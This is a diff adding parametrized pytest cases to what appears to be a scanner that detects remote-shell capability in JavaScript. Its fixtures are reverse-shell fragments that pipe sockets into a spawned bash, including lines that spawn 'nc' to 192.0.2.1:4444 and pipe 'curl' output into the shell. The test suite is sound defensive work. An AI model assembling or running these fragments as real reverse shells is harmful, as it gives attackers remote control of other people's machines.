@@ -294,6 +294,54 @@ def test_a_shell_that_is_connected_to_a_socket():
         assert Capability.REMOTE_SHELL not in found_in_js(socket_shell(**part))
 
 
+PIPES = 'const net = require("net"), cp = require("child_process"); const sh = cp.spawn("bash");\n'
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        "a.stdout.pipe(sh.stdin);",
+        "a.stderr.pipe(sh.stdin);",
+        "a['stdout'].pipe(sh.stdin);",
+        "function f(a) { const from = a.process?.stdout; if (from) from.pipe(sh.stdin); }",
+        "const from = a.stdout;\nlog('stdout');\nfrom.pipe(sh.stdin);",
+        "throw new Error(`no stdout: ${text}`); a.stdout.pipe(sh.stdin);",
+        "const [stdout, stderr] = texts; a.stdout.pipe(sh.stdin);",
+        "const { stdout } = await run(); a.stdout.pipe(sh.stdin);",
+    ],
+)
+def test_the_output_of_a_program_is_no_socket(source):
+    assert Capability.REMOTE_SHELL not in found_in_js(PIPES + source)
+
+
+@pytest.mark.parametrize(
+    "source",
+    [
+        "client.pipe(sh.stdin);",
+        "stdout.pipe(sh.stdin);",
+        "const stdout = client; stdout.pipe(sh.stdin);",
+        "const from = client; from.pipe(sh.stdin);",
+        "const from = client; const other = a.stdout; from.pipe(sh.stdin);",
+        "function f(stdout) { const from = stdout; from.pipe(sh.stdin); }",
+        "let from = a.stdout; from = client; from.pipe(sh.stdin);",
+        "const from = a.stdout; { const from = client; from.pipe(sh.stdin); }",
+        "function f(from) { from.pipe(sh.stdin); } const from = a.stdout; f(client);",
+        "const a = {}; a.stdout = client; a.stdout.pipe(sh.stdin);",
+        "const a = {}; a['stdout'] = client; a.stdout.pipe(sh.stdin);",
+        "const a = { stdout: client }; a.stdout.pipe(sh.stdin);",
+        "const a = { 'stdout': client }; const from = a.stdout; from.pipe(sh.stdin);",
+        "const a = { stdout: $ }; a.stdout.pipe(sh.stdin);",
+        "const a = { ['stdout']: client }; a.stdout.pipe(sh.stdin);",
+        "const a = cp.spawn('nc', ['192.0.2.1', '4444']); a.stdout.pipe(sh.stdin);",
+        "const a = cp.spawn('/usr/bin/openssl', args); a.stdout.pipe(sh.stdin);",
+        "const a = cp.exec('curl 192.0.2.1'); a.stdout.pipe(sh.stdin);",
+        "a.stdout.pipe(sh.stdin); client.pipe(sh.stdin);",
+    ],
+)
+def test_what_only_looks_like_the_output_of_a_program(source):
+    assert Capability.REMOTE_SHELL in found_in_js(PIPES + source)
+
+
 # Findings
 
 
